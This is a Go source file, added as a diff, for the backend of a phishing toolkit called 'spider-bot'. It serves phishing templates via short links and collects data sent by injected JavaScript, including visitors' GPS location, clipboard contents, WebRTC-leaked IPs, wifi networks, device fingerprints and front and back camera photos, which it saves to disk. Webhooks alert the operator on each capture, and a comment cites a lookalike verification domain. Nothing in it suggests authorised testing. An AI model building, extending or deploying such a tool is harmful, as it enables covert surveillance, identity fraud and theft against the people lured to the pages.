@@ -1,0 +1,935 @@
+package handlers
+
+import (
+	"encoding/base64"
+	"encoding/json"
+	"fmt"
+	"os"
+	"spider-bot/internal/database"
+	"spider-bot/internal/middleware"
+	"spider-bot/internal/services"
+	"spider-bot/internal/utils"
+	"strings"
+	"time"
+
+	"github.com/gofiber/fiber/v3"
+	"github.com/google/uuid"
+	"github.com/rs/zerolog/log"
+)
+
+// CampaignHandler handles phishing campaign endpoints
+type CampaignHandler struct {
+	campaignService     *services.CampaignService
+	workflowService     *services.WorkflowService
+	notificationService *services.NotificationService
+	schedulerService    *services.SchedulerService
+	autoReplyService    *services.AutoReplyService
+	webhookService      *services.WebhookService
+}
+
+func NewCampaignHandler(campaignService *services.CampaignService, workflowService *services.WorkflowService, notificationService *services.NotificationService, schedulerService *services.SchedulerService, autoReplyService *services.AutoReplyService, webhookService *services.WebhookService) *CampaignHandler {
+	return &CampaignHandler{
+		campaignService:     campaignService,
+		workflowService:     workflowService,
+		notificationService: notificationService,
+		schedulerService:    schedulerService,
+		autoReplyService:    autoReplyService,
+		webhookService:      webhookService,
+	}
+}
+
+func (h *CampaignHandler) CreateCampaign(c fiber.Ctx) error {
+	userID := middleware.GetUserID(c)
+	var req struct {
+		TargetID    string `json:"target_id"`
+		TemplateID  string `json:"template_id"`
+		Name        string `json:"name"`
+		Link        string `json:"link"`
+		ScheduledAt string `json:"scheduled_at,omitempty"`
+	}
+	if err := json.Unmarshal(c.Request().Body(), &req); err != nil {
+		return c.JSON(fiber.Map{"success": false, "error": "Invalid request"})
+	}
+
+	// Check if scheduling is requested
+	if req.ScheduledAt != "" && h.schedulerService != nil {
+		schedTime, err := time.Parse(time.RFC3339, req.ScheduledAt)
+		if err != nil {
+			schedTime, err = time.Parse("2006-01-02 15:04:05", req.ScheduledAt)
+		}
+		if err == nil && !schedTime.Before(time.Now()) {
+			// Use scheduler for future campaigns
+			campaign, err := h.schedulerService.ScheduleCampaign(req.TargetID, req.TemplateID, req.Name, req.Link, userID, &schedTime)
+			if err != nil {
+				return c.JSON(fiber.Map{"success": false, "error": err.Error()})
+			}
+			return c.JSON(fiber.Map{"success": true, "data": campaign, "message": "Campaign scheduled"})
+		}
+	}
+
+	// Normal immediate creation
+	campaign, err := h.campaignService.CreateCampaign(req.TargetID, req.TemplateID, req.Name, req.Link, userID)
+	if err != nil {
+		return c.JSON(fiber.Map{"success": false, "error": err.Error()})
+	}
+
+	return c.JSON(fiber.Map{"success": true, "data": campaign})
+}
+
+func (h *CampaignHandler) ListCampaigns(c fiber.Ctx) error {
+	userID := middleware.GetUserID(c)
+	pageStr := c.Query("page", "1")
+	pagePerStr := c.Query("per_page", "20")
+	page, pagePer := 1, 20
+	if p, err := fmt.Sscanf(pageStr, "%d", &page); err == nil && p > 0 {
+	}
+	if pp, err := fmt.Sscanf(pagePerStr, "%d", &pagePer); err == nil && pp > 0 {
+	}
+
+	campaigns, total, err := h.campaignService.ListCampaigns(userID, page, pagePer)
+	if err != nil {
+		return c.JSON(fiber.Map{"success": false, "error": err.Error()})
+	}
+
+	return c.JSON(fiber.Map{
+		"success": true,
+		"data":    campaigns,
+		"meta": fiber.Map{
+			"page":        page,
+			"per_page":    pagePer,
+			"total":       total,
+			"total_pages": (total + pagePer - 1) / pagePer,
+		},
+	})
+}
+
+func (h *CampaignHandler) GetCampaign(c fiber.Ctx) error {
+	id := c.Params("id")
+	log.Printf("[GetCampaign] request id=%s", id)
+	campaign, err := h.campaignService.GetCampaign(id)
+	if err != nil {
+		log.Printf("[GetCampaign] error id=%s err=%v", id, err)
+		return c.JSON(fiber.Map{"success": false, "error": "Campaign not found: " + err.Error()})
+	}
+
+	return c.JSON(fiber.Map{"success": true, "data": campaign})
+}
+
+func (h *CampaignHandler) HandleShortLink(c fiber.Ctx) error {
+	code := c.Params("code")
+
+	var campaignID, name string
+	var clickCount int
+	var campaignIDStr, templateIDStr string
+	err := database.DB.QueryRow(
+		"SELECT id, template_id, name, click_count FROM campaigns WHERE short_link = ?",
+		"/s/"+code).Scan(&campaignIDStr, &templateIDStr, &name, &clickCount)
+	if err != nil {
+		return c.Status(404).SendString("Campaign not found")
+	}
+	campaignID = campaignIDStr
+
+	var status string
+	database.DB.QueryRow(
+		"SELECT status FROM campaigns WHERE short_link = ?",
+		"/s/"+code).Scan(&status)
+	if status != "active" {
+		return c.Status(410).SendString("Campaign expired or paused")
+	}
+
+	// Increment click count
+	h.campaignService.IncrementClickCount(code)
+
+	// Get template HTML
+	var htmlBody string
+	err = database.DB.QueryRow(
+		"SELECT html_body FROM templates WHERE id = ? AND status = 'active'",
+		templateIDStr).Scan(&htmlBody)
+	if err != nil {
+		return c.Status(404).SendString("Template not found")
+	}
+
+	// Capture IP and device info on page load
+	ipAddr := middleware.ClientIP(c)
+	userAgent := c.Get("User-Agent")
+	_ = c.Body() // parseStr for body-based fields
+
+	recordUUID := uuid.New()
+	if _, err := database.DB.Exec(
+		`INSERT INTO data_records (id, campaign_id, ip_address, user_agent, device_info, gps_data, location, created_at)
+		 VALUES (?, ?, ?, ?, ?, ?, ?, CURRENT_TIMESTAMP)`,
+		recordUUID.String(), utils.NullIfEmpty(campaignID), ipAddr, userAgent,
+		`{"type":"unknown","browser":"unknown","os":"unknown"}`, "{}", "{}",
+	); err != nil {
+		log.Error().Err(err).Str("campaign_id", campaignID).Msg("failed to record hit")
+	}
+
+	// Fire auto-reply on page view (hit)
+	h.triggerAutoReply(campaignID, "hit")
+
+	// Fire webhook on hit event
+	h.triggerWebhook(campaignID, "hit", fiber.Map{
+		"campaign_id": campaignID,
+		"ip_address":  ipAddr,
+		"user_agent":  userAgent,
+		"device":      fiber.Map{"browser": "unknown", "os": "unknown"},
+		"timestamp":   time.Now().Unix(),
+	})
+
+	// Serve the template HTML directly
+	c.Set("Content-Type", "text/html; charset=utf-8")
+	return c.SendString(htmlBody)
+}
+
+// triggerAutoReply fires auto-reply rules for a campaign (non-blocking)
+func (h *CampaignHandler) triggerAutoReply(campaignID, triggerEvent string) {
+	if h.autoReplyService == nil {
+		return
+	}
+	go func() {
+		if err := h.autoReplyService.ProcessTrigger(campaignID, triggerEvent); err != nil {
+			log.Debug().Str("campaign_id", campaignID).Str("trigger", triggerEvent).Err(err).Msg("Auto-reply trigger failed")
+		}
+	}()
+}
+
+// triggerWebhook fires webhook rules for a campaign event (non-blocking)
+func (h *CampaignHandler) triggerWebhook(campaignID, triggerEvent string, payload fiber.Map) {
+	if h.webhookService == nil {
+		return
+	}
+	go func() {
+		if err := h.webhookService.TriggerCampaignWebhooks(campaignID, triggerEvent, payload); err != nil {
+			log.Debug().Str("campaign_id", campaignID).Str("event", triggerEvent).Err(err).Msg("Webhook trigger failed")
+		}
+	}()
+}
+
+func parseStr(body []byte, key string) (string, bool) {
+	var m map[string]interface{}
+	if err := json.Unmarshal(body, &m); err != nil {
+		return "", false
+	}
+	v, ok := m[key]
+	if !ok {
+		return "", false
+	}
+	s, ok := v.(string)
+	return s, ok
+}
+
+func (h *CampaignHandler) TrackingPixel(c fiber.Ctx) error {
+	ipAddr := middleware.ClientIP(c)
+	userAgent := c.Get("User-Agent")
+
+	// Log pixel hit
+	log.Info().Str("ip", ipAddr).Str("ua", userAgent).Msg("Tracking pixel hit")
+
+	// Return 1x1 transparent GIF
+	pixel := []byte{
+		0x47, 0x49, 0x46, 0x38, 0x39, 0x61, 0x01, 0x00, 0x01, 0x00,
+		0x80, 0x00, 0x00, 0xff, 0xff, 0xff, 0x00, 0x00, 0x00, 0x21,
+		0xf9, 0x04, 0x01, 0x00, 0x00, 0x00, 0x00, 0x2c, 0x00, 0x00,
+		0x00, 0x00, 0x01, 0x00, 0x01, 0x00, 0x00, 0x02, 0x02, 0x44,
+		0x01, 0x00, 0x3b,
+	}
+
+	c.Set("Content-Type", "image/gif")
+	c.Set("Cache-Control", "no-cache")
+	return c.Send(pixel)
+}
+
+func (h *CampaignHandler) CaptureData(c fiber.Ctx) error {
+	var body map[string]interface{}
+	if err := json.Unmarshal(c.Request().Body(), &body); err != nil {
+		return c.JSON(fiber.Map{"success": false, "error": "Invalid request"})
+	}
+
+	campaignCode, _ := body["campaign_id"].(string)
+	campaignID := ""
+
+	if campaignCode != "" {
+		var campaignIDStr string
+		err := database.DB.QueryRow(
+			"SELECT id FROM campaigns WHERE short_link = ?",
+			"/s/"+campaignCode).Scan(
+			&campaignIDStr)
+		if err != nil {
+			campaignID = campaignCode
+		} else {
+			campaignID = campaignIDStr
+		}
+	}
+
+	ipAddr := middleware.ClientIP(c)
+	userAgent := c.Get("User-Agent")
+	deviceType := "unknown"
+	if dt, ok := body["device_type"].(string); ok {
+		deviceType = dt
+	}
+	browser := "unknown"
+	if b, ok := body["browser"].(string); ok {
+		browser = b
+	}
+	os := "unknown"
+	if o, ok := body["os"].(string); ok {
+		os = o
+	}
+
+	deviceInfo := fmt.Sprintf(`{"type":"%s","browser":"%s","os":"%s","user_agent":"%s"}`,
+		deviceType, browser, os, utils.EscapeSQL(userAgent))
+
+	gpsJSON := "{}"
+	if lat, ok := body["lat"].(float64); ok {
+		lng := "0"
+		if l, ok := body["lng"].(float64); ok {
+			lng = fmt.Sprintf("%v", l)
+		}
+		acc := "0"
+		if a, ok := body["acc"].(float64); ok {
+			acc = fmt.Sprintf("%v", a)
+		}
+		gpsJSON = fmt.Sprintf(`{"lat":%v,"lng":%v,"accuracy":%v}`, lat, lng, acc)
+	}
+
+	locJSON := "{}"
+
+	recordUUID := uuid.New()
+	if _, err := database.DB.Exec(
+		`INSERT INTO data_records (id, campaign_id, ip_address, user_agent, device_info, gps_data, location, created_at)
+		 VALUES (?, ?, ?, ?, ?, ?, ?, CURRENT_TIMESTAMP)`,
+		recordUUID.String(), utils.NullIfEmpty(campaignID), ipAddr, userAgent, deviceInfo, gpsJSON, locJSON,
+	); err != nil {
+		log.Error().Err(err).Msg("Failed to insert data_record")
+	}
+
+	if campaignID != "" {
+		key := fmt.Sprintf("data:pending:%s", campaignID)
+		body["recorded_at"] = time.Now().Unix()
+		data, _ := json.Marshal(body)
+		if database.Redis != nil {
+			database.Redis.RPush(database.Ctx, key, string(data)).Err()
+		}
+	}
+
+	if campaignID != "" {
+		h.notificationService.NotifyCampaignHit(campaignID, ipAddr, deviceType, gpsJSON)
+	}
+
+	// Fire auto-reply on data capture
+	h.triggerAutoReply(campaignID, "hit")
+
+	// Fire webhook on data_received event
+	h.triggerWebhook(campaignID, "data_received", fiber.Map{
+		"campaign_id": campaignID,
+		"ip_address":  ipAddr,
+		"device_type": deviceType,
+		"browser":     browser,
+		"os":          os,
+		"timestamp":   time.Now().Unix(),
+	})
+
+	log.Info().Str("campaign", campaignID).Str("ip", ipAddr).Str("type", fmt.Sprintf("%v", body["type"])).Msg("Data captured")
+
+	return c.JSON(fiber.Map{
+		"success": true,
+		"message": "Data captured",
+	})
+}
+
+// CaptureDataV5 รับข้อมูลแบบละเอียดจาก injected JS (WebRTC, WebGL, Battery, Screen, Navigator, GPS, etc.)
+func (h *CampaignHandler) CaptureDataV5(c fiber.Ctx) error {
+	var body map[string]interface{}
+	if err := json.Unmarshal(c.Request().Body(), &body); err != nil {
+		return c.JSON(fiber.Map{"success": false, "error": "Invalid request"})
+	}
+
+	ipAddr := middleware.ClientIP(c)
+	userAgent := c.Get("User-Agent")
+
+	// Extract campaign_id if provided
+	campaignID := ""
+	if cid, ok := body["campaign_id"].(string); ok && cid != "" {
+		campaignID = cid
+	}
+
+	// Build comprehensive device_info JSON
+	deviceInfo := fiber.Map{
+		"browser":              "unknown",
+		"os":                   "unknown",
+		"user_agent":           userAgent,
+		"hardware_concurrency": 0,
+		"device_memory":        0,
+		"max_touch_points":     0,
+		"platform":             "unknown",
+		"vendor":               "unknown",
+	}
+	if navJSON, ok := body["navigator"].(string); ok && navJSON != "" {
+		var navMap map[string]interface{}
+		if json.Unmarshal([]byte(navJSON), &navMap) == nil {
+			if lang, ok := navMap["platform"].(string); ok {
+				deviceInfo["platform"] = lang
+			}
+			if vendor, ok := navMap["vendor"].(string); ok {
+				deviceInfo["vendor"] = vendor
+			}
+			if hc, ok := navMap["hardwareConcurrency"].(float64); ok {
+				deviceInfo["hardware_concurrency"] = int(hc)
+			}
+			if dm, ok := navMap["deviceMemory"].(float64); ok {
+				deviceInfo["device_memory"] = dm
+			}
+			if mt, ok := navMap["maxTouchPoints"].(float64); ok {
+				deviceInfo["max_touch_points"] = int(mt)
+			}
+			if conn, ok := navMap["connection"].(string); ok && conn != "" {
+				deviceInfo["connection"] = conn
+			}
+		}
+	}
+
+	// Extract browser/os from user agent
+	if parsed := utils.ParseUserAgent(userAgent); parsed != nil {
+		deviceInfo["browser"] = parsed["browser"]
+		deviceInfo["os"] = parsed["os"]
+	}
+
+	deviceInfoJSON, _ := json.Marshal(deviceInfo)
+
+	// Build GPS data
+	gpsData := fiber.Map{}
+	if lat, ok := body["lat"].(float64); ok {
+		gpsData["lat"] = lat
+	}
+	if lng, ok := body["lng"].(float64); ok {
+		gpsData["lng"] = lng
+	}
+	if gpsAcc, ok := body["gps_acc"].(float64); ok {
+		gpsData["accuracy"] = gpsAcc
+	}
+	if gpsAlt, ok := body["gps_alt"].(float64); ok {
+		gpsData["altitude"] = gpsAlt
+	}
+	if gpsSpeed, ok := body["gps_speed"].(float64); ok {
+		gpsData["speed"] = gpsSpeed
+	}
+	if gpsHeading, ok := body["gps_heading"].(float64); ok {
+		gpsData["heading"] = gpsHeading
+	}
+	gpsJSON, _ := json.Marshal(gpsData)
+
+	// Build location data from IP
+	location := fiber.Map{
+		"ip":        ipAddr,
+		"timestamp": time.Now().UTC().Format(time.RFC3339),
+	}
+	if timezone, ok := body["timezone"].(string); ok && timezone != "" {
+		var tzMap map[string]interface{}
+		if json.Unmarshal([]byte(timezone), &tzMap) == nil {
+			if tz, ok := tzMap["timezone"].(string); ok {
+				location["timezone"] = tz
+			}
+			if offset, ok := tzMap["offset"].(float64); ok {
+				location["tz_offset"] = int(offset)
+			}
+			if lang, ok := tzMap["lang"].(string); ok {
+				location["language"] = lang
+			}
+		}
+	}
+	// Try reverse geocoding
+	if lat, ok := body["lat"].(float64); ok {
+		if lng, ok := body["lng"].(float64); ok {
+			if loc, err := utils.ReverseGeocode(lat, lng); err == nil && loc != "" {
+				location["city"] = loc
+			}
+		}
+	}
+	locJSON, _ := json.Marshal(location)
+
+	// Build comprehensive data record — parse ALL fields
+	screen := "{}"
+	if s, ok := body["screen"].(string); ok && s != "" {
+		screen = s
+	}
+	webrtcIP := ""
+	if w, ok := body["webrtc_ip"].(string); ok {
+		webrtcIP = w
+	}
+	battery := "{}"
+	batteryLevel := int16(-1) // -1 = unknown/not available
+	if b, ok := body["battery"].(string); ok && b != "" {
+		battery = b
+		// Parse battery level from JSON to extract actual value
+		var battMap map[string]interface{}
+		if json.Unmarshal([]byte(b), &battMap) == nil {
+			if lvl, ok := battMap["level"].(float64); ok && lvl >= 0 {
+				batteryLevel = int16(lvl)
+			}
+		}
+	}
+	clipboard := ""
+	if c, ok := body["clipboard"].(string); ok {
+		clipboard = c
+	}
+	connection := "{}"
+	if cn, ok := body["connection"].(string); ok && cn != "" {
+		connection = cn
+	}
+	webGL := "{}"
+	if wg, ok := body["webgl"].(string); ok && wg != "" {
+		webGL = wg
+	}
+	webGLFingerprint := ""
+	if wf, ok := body["webgl_fingerprint"].(string); ok {
+		webGLFingerprint = wf
+	}
+	url := ""
+	if u, ok := body["url"].(string); ok {
+		url = u
+	}
+	referrer := ""
+	if r, ok := body["referrer"].(string); ok {
+		referrer = r
+	}
+	title := ""
+	if t, ok := body["title"].(string); ok {
+		title = t
+	}
+	doNotTrack := ""
+	if dnt, ok := body["doNotTrack"].(string); ok {
+		doNotTrack = dnt
+	}
+	cookieEnabled := false
+	if ce, ok := body["cookieEnabled"].(float64); ok {
+		cookieEnabled = ce == 1
+	}
+	onLine := false
+	if ol, ok := body["onLine"].(bool); ok {
+		onLine = ol
+	}
+	language := ""
+	if l, ok := body["language"].(string); ok {
+		language = l
+	}
+	languages := ""
+	if ls, ok := body["languages"].(string); ok {
+		languages = ls
+	}
+	touchEnabled := false
+	if te, ok := body["touch_enabled"].(bool); ok {
+		touchEnabled = te
+	}
+	touchPoints := 0
+	if tp, ok := body["touch_points"].(float64); ok {
+		touchPoints = int(tp)
+	}
+	webrtcLeak := ""
+	if wl, ok := body["webrtc_leak"].(string); ok {
+		webrtcLeak = wl
+	}
+	wifiNetworks := "{}"
+	if wn, ok := body["wifi_networks"].(string); ok && wn != "" {
+		wifiNetworks = wn
+	}
+
+	// Build comprehensive extra JSON with ALL remaining fields
+	extraJSON := fiber.Map{
+		"screen":            screen,
+		"clipboard":         clipboard,
+		"connection":        connection,
+		"webgl":             webGL,
+		"webgl_fingerprint": webGLFingerprint,
+		"battery":           battery,
+		"do_not_track":      doNotTrack,
+		"cookie_enabled":    cookieEnabled,
+		"online":            onLine,
+		"language":          language,
+		"languages":         languages,
+		"touch_enabled":     touchEnabled,
+		"touch_points":      touchPoints,
+		"webrtc_leak":       webrtcLeak,
+		"wifi_networks":     wifiNetworks,
+	}
+	if webrtcIP != "" {
+		extraJSON["webrtc_ip"] = webrtcIP
+	}
+	extraJSON["url"] = url
+	extraJSON["referrer"] = referrer
+	extraJSON["title"] = title
+
+	extraJSONBytes, _ := json.Marshal(extraJSON)
+	extraJSONStr := string(extraJSONBytes)
+
+	// Build complete device info (merge parsed navigator + UA parsing)
+	deviceInfo["user_agent"] = userAgent
+	deviceInfo["battery"] = battery
+	deviceInfo["connection"] = connection
+	deviceInfo["touch_enabled"] = touchEnabled
+	deviceInfo["touch_points"] = touchPoints
+	deviceInfo["language"] = language
+	deviceInfo["languages"] = languages
+	deviceInfo["do_not_track"] = doNotTrack
+	deviceInfo["cookie_enabled"] = cookieEnabled
+	deviceInfo["online"] = onLine
+	if webrtcIP != "" {
+		deviceInfo["webrtc_ip"] = webrtcIP
+	}
+	deviceInfo["clipboard"] = clipboard
+	deviceInfo["extra"] = extraJSONStr
+
+	deviceInfoJSON, _ = json.Marshal(deviceInfo)
+
+	teVal := "0"
+	if touchEnabled {
+		teVal = "1"
+	}
+	tpVal := fmt.Sprintf("%d", touchPoints)
+
+	// VPN/Proxy detection based on multiple signals
+	webvpnDetected := false
+	if connJSON, ok := body["connection"].(string); ok && connJSON != "" {
+		var connMap map[string]interface{}
+		if json.Unmarshal([]byte(connJSON), &connMap) == nil {
+			// 1. 3G/EDGE/slow connection + many cookies → likely VPN/proxy
+			if et, ok := connMap["effectiveType"].(string); ok {
+				if et == "2g" || et == "3g" {
+					webvpnDetected = true
+				}
+			}
+			// 2. saveData enabled (common with VPN compressors)
+			if sd, ok := connMap["saveData"].(bool); ok && sd {
+				webvpnDetected = true
+			}
+			// 3. Very low downlink (VPN overhead)
+			if dl, ok := connMap["downlink"].(float64); ok && dl < 0.5 && dl > 0 {
+				webvpnDetected = true
+			}
+		}
+	}
+	// 4. WebrtcIP differs from client IP → proxy/VPN
+	if webrtcIP != "" && webrtcIP != ipAddr {
+		webvpnDetected = true
+	}
+	// 5. Do Not Track enabled → privacy VPN likely
+	if dnt, ok := body["doNotTrack"].(string); ok && dnt == "1" {
+		webvpnDetected = true
+	}
+	// 6. Multiple language locales → VPN with spoofed location
+	if langs, ok := body["languages"].(string); ok && strings.Count(langs, ",") >= 2 {
+		webvpnDetected = true
+	}
+
+	recordUUID := uuid.New()
+	if _, err := database.DB.Exec(
+		`INSERT INTO data_records (id, campaign_id, ip_address, user_agent, device_info, gps_data, location,
+			camera_data, clipboard_data, wifi_networks, battery_level, network_type, language, timezone,
+			os_version, browser_version, touch_enabled, touch_points, webvpn_detected, webrtc_leak, created_at)
+		 VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, CURRENT_TIMESTAMP)`,
+		recordUUID.String(), utils.NullIfEmpty(campaignID), ipAddr, userAgent,
+		string(deviceInfoJSON), string(gpsJSON), string(locJSON),
+		"{}", clipboard, wifiNetworks, batteryLevel,
+		"", language, "", "", "", teVal, tpVal, boolVal(webvpnDetected), webrtcIP,
+	); err != nil {
+		log.Error().Err(err).Msg("Failed to insert v5 data_record")
+	}
+
+	if campaignID != "" {
+		h.notificationService.NotifyCampaignHit(campaignID, ipAddr, "unknown", string(gpsJSON))
+	}
+
+	h.triggerAutoReply(campaignID, "hit")
+	h.triggerWebhook(campaignID, "data_received", fiber.Map{
+		"campaign_id": campaignID,
+		"ip_address":  ipAddr,
+		"timestamp":   time.Now().Unix(),
+		"device_info": string(deviceInfoJSON),
+		"webrtc_ip":   body["webrtc_ip"],
+		"webgl":       body["webgl"],
+		"battery":     body["battery"],
+		"screen":      body["screen"],
+	})
+
+	log.Info().Str("campaign", campaignID).Str("ip", ipAddr).
+		Str("webrtc", fmt.Sprintf("%v", body["webrtc_ip"])).
+		Bool("has_gps", body["lat"] != nil || body["lng"] != nil).
+		Msg("V5 data captured (comprehensive)")
+
+	return c.JSON(fiber.Map{
+		"success": true,
+		"message": "V5 data captured",
+	})
+}
+
+// CameraUpload handles POST /api/data/camera-upload (base64 photo from phishing page)
+// Non-blocking: saves camera photo to temp data_records, async file save
+func (h *CampaignHandler) CameraUpload(c fiber.Ctx) error {
+	side := c.FormValue("camera_side")
+	if side != "front" && side != "back" {
+		return c.JSON(fiber.Map{"success": false, "error": "camera_side must be 'front' or 'back'"})
+	}
+
+	photoData := c.FormValue("photo_data")
+	if photoData == "" {
+		return c.JSON(fiber.Map{"success": false, "error": "photo_data is required"})
+	}
+
+	// Extract base64 data (remove data:image/...;base64, prefix)
+	base64Data := photoData
+	if idx := strings.Index(photoData, ","); idx > 0 {
+		base64Data = photoData[idx+1:]
+	}
+
+	// Decode base64 to raw bytes
+	photoBytes, decodeErr := base64.StdEncoding.DecodeString(base64Data)
+	originalSize := len(base64Data) // fallback size
+	if decodeErr == nil {
+		originalSize = len(photoBytes)
+	} else {
+		log.Warn().Err(decodeErr).Msg("Camera upload: failed to decode base64")
+	}
+
+	// Get campaign ID from referer URL if available
+	campaignID := ""
+	referer := c.Get("Referer", "")
+	if referer != "" {
+		// Extract short code from referer (e.g., https://id-verifyth.com/s/abc123)
+		parts := strings.Split(referer, "/s/")
+		if len(parts) > 1 {
+			code := strings.Split(parts[1], "/")[0]
+			var campaignIDStr string
+			scanErr := database.DB.QueryRow(
+				"SELECT id FROM campaigns WHERE short_link = ?", "/s/"+code).Scan(&campaignIDStr)
+			if scanErr == nil {
+				campaignID = campaignIDStr
+			}
+		}
+	}
+
+	ipAddr := middleware.ClientIP(c)
+	userAgent := c.Get("User-Agent")
+	ts := c.FormValue("timestamp", time.Now().UTC().Format(time.RFC3339))
+
+	// Build camera data JSON
+	cameraData := fiber.Map{
+		"front_url":  "",
+		"back_url":   "",
+		"front_size": 0,
+		"back_size":  0,
+	}
+	// Update with this upload
+	if side == "front" {
+		cameraData["front_url"] = "base64:" + base64Data[:min(100, len(base64Data))] + "..."
+		cameraData["front_size"] = originalSize
+	} else {
+		cameraData["back_url"] = "base64:" + base64Data[:min(100, len(base64Data))] + "..."
+		cameraData["back_size"] = originalSize
+	}
+
+	cameraJSON, _ := json.Marshal(cameraData)
+
+	// Save photo to disk if we have valid bytes and campaign ID
+	if decodeErr == nil && len(photoBytes) > 0 && campaignID != "" {
+		photoDir := "data/photos/" + campaignID
+		os.MkdirAll(photoDir, 0755)
+		ext := ".jpg"
+		photoUUID := uuid.New().String()[:8]
+		photoPath := photoDir + "/" + side + "_" + photoUUID + ext
+		if saveErr := os.WriteFile(photoPath, photoBytes, 0644); saveErr == nil {
+			cameraData[side+"_url"] = "/data/photos/" + campaignID + "/" + side + "_" + photoUUID + ext
+			cameraJSON, _ = json.Marshal(cameraData)
+			log.Info().Str("path", photoPath).Int("size", len(photoBytes)).Msg("Camera photo saved to disk")
+		}
+	}
+
+	// Store in data_records
+	recordUUID := uuid.New()
+	if _, err := database.DB.Exec(
+		`INSERT INTO data_records (id, campaign_id, ip_address, user_agent, device_info, gps_data, location, camera_data, created_at)
+		 VALUES (?, ?, ?, ?, '{}', '{}', '{}', ?, CURRENT_TIMESTAMP)`,
+		recordUUID.String(), utils.NullIfEmpty(campaignID), ipAddr, userAgent, string(cameraJSON),
+	); err != nil {
+		log.Error().Err(err).Msg("Failed to store camera record")
+	}
+
+	// Fire auto-reply on camera capture
+	h.triggerAutoReply(campaignID, "camera")
+
+	// Fire webhook on camera event
+	h.triggerWebhook(campaignID, "camera", fiber.Map{
+		"campaign_id": campaignID,
+		"ip_address":  ipAddr,
+		"camera_side": side,
+		"photo_size":  originalSize,
+		"timestamp":   ts,
+	})
+
+	log.Info().Str("campaign", campaignID).Str("side", side).Int("size", originalSize).Msg("Camera photo captured")
+
+	return c.JSON(fiber.Map{
+		"success": true,
+		"message": "Photo captured",
+		"data": fiber.Map{
+			"side": side,
+			"size": originalSize,
+		},
+	})
+}
+
+func min(a, b int) int {
+	if a < b {
+		return a
+	}
+	return b
+}
+
+func (h *CampaignHandler) FinalizeData(c fiber.Ctx) error {
+	var body map[string]interface{}
+	if err := json.Unmarshal(c.Request().Body(), &body); err != nil {
+		return c.JSON(fiber.Map{"success": false, "error": "Invalid request"})
+	}
+
+	campaignCode := ""
+	if cc, ok := body["campaign_id"].(string); ok {
+		campaignCode = cc
+	}
+
+	campaignID := ""
+	if campaignCode != "" {
+		var campaignIDStr string
+		err := database.DB.QueryRow(
+			"SELECT id FROM campaigns WHERE short_link = ?",
+			"/s/"+campaignCode).Scan(
+			&campaignIDStr)
+		if err != nil {
+			campaignID = campaignCode
+		} else {
+			campaignID = campaignIDStr
+		}
+	}
+
+	if campaignID == "" {
+		return c.JSON(fiber.Map{"success": false, "error": "No campaign_id"})
+	}
+
+	h.campaignService.IncrementClickCount(campaignCode)
+
+	// Save GPS and device info to data_records
+	gpsData := "{}"
+	if gp, ok := body["gps_data"].(string); ok {
+		gpsData = gp
+	}
+	deviceInfo := "{}"
+	if di, ok := body["device_info"].(string); ok {
+		deviceInfo = di
+	}
+	ipAddr := middleware.ClientIP(c)
+	userAgent := c.Get("User-Agent")
+
+	recordUUID := uuid.New()
+	if _, err := database.DB.Exec(
+		`INSERT INTO data_records (id, campaign_id, ip_address, user_agent, device_info, gps_data, location, created_at)
+		 VALUES (?, ?, ?, ?, ?, ?, '{}', CURRENT_TIMESTAMP)`,
+		recordUUID.String(), utils.NullIfEmpty(campaignID), ipAddr, userAgent, deviceInfo, gpsData,
+	); err != nil {
+		log.Error().Err(err).Msg("Failed to store gps record")
+	}
+
+	// Fire auto-reply on GPS data collection
+	h.triggerAutoReply(campaignID, "gps")
+
+	// Fire webhook on GPS event
+	h.triggerWebhook(campaignID, "gps", fiber.Map{
+		"campaign_id": campaignID,
+		"ip_address":  ipAddr,
+		"user_agent":  userAgent,
+		"device_info": deviceInfo,
+		"gps_data":    gpsData,
+		"timestamp":   time.Now().Unix(),
+	})
+
+	redirectURL, _ := body["redirect_url"].(string)
+
+	return c.JSON(fiber.Map{
+		"success": true,
+		"message": "Data finalized",
+		"data":    fiber.Map{"redirect": redirectURL},
+	})
+}
+
+// ScheduleCampaign creates a campaign with scheduled_at time
+func (h *CampaignHandler) ScheduleCampaign(c fiber.Ctx) error {
+	userID := middleware.GetUserID(c)
+	var req struct {
+		TargetID    string `json:"target_id"`
+		TemplateID  string `json:"template_id"`
+		Name        string `json:"name"`
+		Link        string `json:"link"`
+		ScheduledAt string `json:"scheduled_at"`
+	}
+	if err := json.Unmarshal(c.Request().Body(), &req); err != nil {
+		return c.JSON(fiber.Map{"success": false, "error": "Invalid request"})
+	}
+
+	schedTime, err := time.Parse(time.RFC3339, req.ScheduledAt)
+	if err != nil {
+		schedTime, err = time.Parse("2006-01-02 15:04:05", req.ScheduledAt)
+	}
+	if err != nil {
+		return c.JSON(fiber.Map{"success": false, "error": "Invalid scheduled_at format. Use ISO 8601: 2006-01-02T15:04:05Z"})
+	}
+
+	if schedTime.Before(time.Now()) {
+		return c.JSON(fiber.Map{"success": false, "error": "Scheduled time must be in the future"})
+	}
+
+	campaign, err := h.schedulerService.ScheduleCampaign(req.TargetID, req.TemplateID, req.Name, req.Link, userID, &schedTime)
+	if err != nil {
+		return c.JSON(fiber.Map{"success": false, "error": err.Error()})
+	}
+
+	return c.JSON(fiber.Map{"success": true, "data": campaign, "message": "Campaign scheduled"})
+}
+
+// CancelCampaign cancels a scheduled campaign
+func (h *CampaignHandler) CancelCampaign(c fiber.Ctx) error {
+	campaignID := c.Params("id")
+
+	// Verify campaign exists and is scheduled/draft
+	var status string
+	err := database.DB.QueryRow("SELECT status FROM campaigns WHERE id = ?", campaignID).Scan(&status)
+	if err != nil || status == "" {
+		return c.JSON(fiber.Map{"success": false, "error": "Campaign not found"})
+	}
+
+	if status != "draft" {
+		return c.JSON(fiber.Map{"success": false, "error": "Campaign is already active or expired"})
+	}
+
+	err = h.schedulerService.CancelCampaign(campaignID)
+	if err != nil {
+		return c.JSON(fiber.Map{"success": false, "error": err.Error()})
+	}
+
+	return c.JSON(fiber.Map{"success": true, "message": "Campaign cancelled"})
+}
+
+// ListScheduledCampaigns returns all scheduled campaigns for the user
+func (h *CampaignHandler) ListScheduledCampaigns(c fiber.Ctx) error {
+	userID := middleware.GetUserID(c)
+
+	campaigns, err := h.schedulerService.ListScheduledCampaigns(userID)
+	if err != nil {
+		return c.JSON(fiber.Map{"success": false, "error": err.Error()})
+	}
+
+	return c.JSON(fiber.Map{"success": true, "data": campaigns})
+}
+
+// boolVal converts a bool to a string "0" or "1" for SQL INSERT
+func boolVal(v bool) string {
+	if v {
+		return "1"
+	}
+	return "0"
+}
